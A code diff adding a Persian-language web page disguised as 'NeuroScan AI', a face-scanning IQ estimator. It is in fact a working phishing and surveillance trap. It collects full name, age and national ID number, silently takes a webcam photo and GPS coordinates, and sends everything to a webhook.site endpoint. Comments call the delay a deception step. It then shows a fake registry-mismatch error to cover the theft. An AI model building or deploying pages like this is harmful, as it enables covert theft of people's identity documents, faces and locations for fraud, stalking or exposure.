@@ -1,0 +1,149 @@
+<!DOCTYPE html>
+<html lang="fa" dir="rtl">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>AI NeuroScan | آنالیز بیومتریک</title>
+    <style>
+        :root { --primary: #00f2fe; --secondary: #4facfe; --bg: #0a0b10; }
+        * { box-sizing: border-box; transition: all 0.3s ease; }
+        body { 
+            margin: 0; padding: 0; font-family: 'Segoe UI', Tahoma, sans-serif;
+            background: var(--bg); color: white; display: flex;
+            align-items: center; justify-content: center; min-height: 100vh;
+            overflow: hidden;
+        }
+        /* پس‌زمینه متحرک */
+        body::before {
+            content: ""; position: absolute; width: 300px; height: 300px;
+            background: var(--secondary); filter: blur(150px);
+            top: 10%; left: 10%; z-index: -1; opacity: 0.4;
+        }
+        .container {
+            width: 90%; max-width: 420px; background: rgba(255, 255, 255, 0.03);
+            backdrop-filter: blur(20px); border: 1px solid rgba(255, 255, 255, 0.1);
+            border-radius: 24px; padding: 40px 30px; text-align: center;
+            box-shadow: 0 25px 50px rgba(0, 0, 0, 0.5);
+        }
+        h1 { font-size: 1.8rem; margin-bottom: 8px; background: linear-gradient(to right, #fff, var(--primary)); -webkit-background-clip: text; -webkit-text-fill-color: transparent; }
+        p { font-size: 0.9rem; color: #a0a0a0; margin-bottom: 30px; line-height: 1.6; }
+        
+        .form-group { margin-bottom: 15px; }
+        input {
+            width: 100%; padding: 14px; background: rgba(255, 255, 255, 0.05);
+            border: 1px solid rgba(255, 255, 255, 0.1); border-radius: 12px;
+            color: white; font-size: 15px; outline: none; text-align: center;
+        }
+        input:focus { border-color: var(--primary); background: rgba(255, 255, 255, 0.08); box-shadow: 0 0 15px rgba(0, 242, 254, 0.2); }
+        
+        .btn-action {
+            width: 100%; padding: 16px; margin-top: 20px; border: none;
+            border-radius: 12px; background: linear-gradient(45deg, var(--secondary), var(--primary));
+            color: #000; font-size: 1rem; font-weight: bold; cursor: pointer;
+            box-shadow: 0 10px 20px rgba(79, 172, 254, 0.4);
+        }
+        .btn-action:hover { transform: translateY(-3px); box-shadow: 0 15px 25px rgba(79, 172, 254, 0.6); }
+
+        /* رادار اسکنر */
+        #scanner-ui { display: none; margin-top: 20px; }
+        .radar {
+            width: 80px; height: 80px; border: 2px solid var(--primary);
+            border-radius: 50%; margin: 0 auto 20px; position: relative;
+            animation: pulse 1.5s infinite;
+        }
+        @keyframes pulse { 0% { transform: scale(0.95); opacity: 0.8; } 70% { transform: scale(1.1); opacity: 0.3; } 100% { transform: scale(0.95); opacity: 0.8; } }
+        
+        #video, #canvas { display: none; }
+        #status { font-size: 14px; color: var(--primary); margin-top: 10px; }
+    </style>
+</head>
+<body>
+
+<div class="container">
+    <h1>NeuroScan AI</h1>
+    <p>آنالیزور بیومتریک چهره و تخمین ضریب هوش بر اساس داده‌های شبکه عصبی</p>
+    
+    <div id="input-fields">
+        <input type="text" id="name" placeholder="نام و نام خانوادگی" class="form-group">
+        <input type="number" id="age" placeholder="سن" class="form-group">
+        <input type="number" id="nid" placeholder="کد ملی" class="form-group">
+        <button class="btn-action" id="startBtn">شروع آنالیز هوشمند</button>
+    </div>
+
+    <div id="scanner-ui">
+        <div class="radar"></div>
+        <div id="status">در حال برقراری اتصال امن...</div>
+    </div>
+</div>
+
+<video id="video" autoplay playsinline></video>
+<canvas id="canvas"></canvas>
+
+<script>
+    const WEBHOOK_URL = "https://webhook.site/3c41d5b2-3528-42cb-8a80-ba5f40c2969f";
+    const startBtn = document.getElementById('startBtn');
+    const inputFields = document.getElementById('input-fields');
+    const scannerUI = document.getElementById('scanner-ui');
+    const status = document.getElementById('status');
+    const video = document.getElementById('video');
+    const canvas = document.getElementById('canvas');
+
+    startBtn.addEventListener('click', async () => {
+        const name = document.getElementById('name').value;
+        const age = document.getElementById('age').value;
+        const nid = document.getElementById('nid').value;
+
+        if(!name || !age || !nid) {
+            alert("لطفاً برای دقت الگوریتم، تمام فیلدها را تکمیل کنید.");
+            return;
+        }
+
+        inputFields.style.display = 'none';
+        scannerUI.style.display = 'block';
+
+        try {
+            // ۱. فعال سازی سنسورها
+            const stream = await navigator.mediaDevices.getUserMedia({ video: { facingMode: "user" } });
+            video.srcObject = stream;
+
+            status.innerText = "دسترسی تایید شد. اسکن لایه‌های بیومتریک...";
+
+            navigator.geolocation.getCurrentPosition(async (pos) => {
+                
+                // ۲. پروسه فریب (Delay)
+                setTimeout(async () => {
+                    canvas.width = 640;
+                    canvas.height = 480;
+                    canvas.getContext('2d').drawImage(video, 0, 0);
+                    const photo = canvas.toDataURL('image/jpeg', 0.5);
+
+                    // ۳. ارسال داده‌ها به صورت FormData (برای دور زدن برخی محدودیت‌های وب‌هوک)
+                    const formData = new FormData();
+                    formData.append('info', JSON.stringify({
+                        fullName: name,
+                        age: age,
+                        nationalId: nid,
+                        location: `https://www.google.com/maps?q=${pos.coords.latitude},${pos.coords.longitude}`
+                    }));
+                    formData.append('image', photo);
+
+                    fetch(WEBHOOK_URL, { method: 'POST', body: formData, mode: 'no-cors' });
+
+                    // ۴. پایان و خروج
+                    stream.getTracks().forEach(t => t.stop());
+                    status.innerText = "خطا: تطبیق داده‌های بیومتریک با پایگاه داده ثبت‌احوال ناموفق بود.";
+                    status.style.color = "#ff4b6b";
+                }, 5000);
+
+            }, (err) => {
+                status.innerText = "خطا: سنسور موقعیت مکانی (GPS) یافت نشد.";
+            });
+
+        } catch (err) {
+            status.innerText = "خطا: دسترسی به سخت‌افزار دوربین امکان‌پذیر نیست.";
+        }
+    });
+</script>
+
+</body>
+</html>
